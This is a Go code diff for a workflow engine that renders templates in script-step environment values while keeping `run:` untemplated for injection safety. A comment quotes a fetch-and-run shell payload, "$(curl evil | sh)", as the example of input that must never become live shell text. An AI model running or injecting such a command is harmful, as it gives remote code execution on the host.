@@ -54,14 +54,32 @@ func formatPromptNumber(n float64) string {
 }
 
 // renderStepTree renders prompt templates in step and its in-dispatch agent
-// children (parallel children, a foreach inner step). It is called at dispatch
-// time on the scheduler goroutine so r.stepStates/r.event are never read from a
-// worker. Nested slices/pointers are copied: the live workflow config must not
-// be mutated. A `type: workflow` node is left untouched — its child instance
-// re-enters driveDAG, which renders its own steps at their dispatch.
+// children (parallel children, a foreach inner step), and the VALUES of the
+// step's env overlay. It is called at dispatch time on the scheduler goroutine
+// so r.stepStates/r.event are never read from a worker. Nested slices/pointers
+// are copied: the live workflow config must not be mutated. A `type: workflow`
+// node is left untouched — its child instance re-enters driveDAG, which renders
+// its own steps at their dispatch.
+//
+// Env values are rendered for a SCRIPT step, because that is the only channel
+// it has: `run:` is deliberately never templated, so a ticket title containing
+// "$(curl evil | sh)" can never become live shell text. An unresolved
+// placeholder stays visible, exactly as it does in a prompt.
+//
+// Only script steps are rendered. An agent step's env reaches its runner
+// verbatim today, and a resolvable `${{ … }}` in an agent env value changing
+// shape under the operator's feet — silently, and with no config edit to
+// explain it — is not a change an unrelated feature should make.
 func renderStepTree(step config.StepConfig, ctx EvalContext) config.StepConfig {
 	step.Prompt = renderPromptTemplate(step.Prompt, ctx)
 	step.SummaryPrompt = renderPromptTemplate(step.SummaryPrompt, ctx)
+	if step.StepType() == config.StepTypeScript && len(step.Env) > 0 {
+		env := make(map[string]string, len(step.Env))
+		for k, v := range step.Env {
+			env[k] = renderPromptTemplate(v, ctx)
+		}
+		step.Env = env
+	}
 	if step.StepType() == config.StepTypeWorkflow {
 		return step
 	}
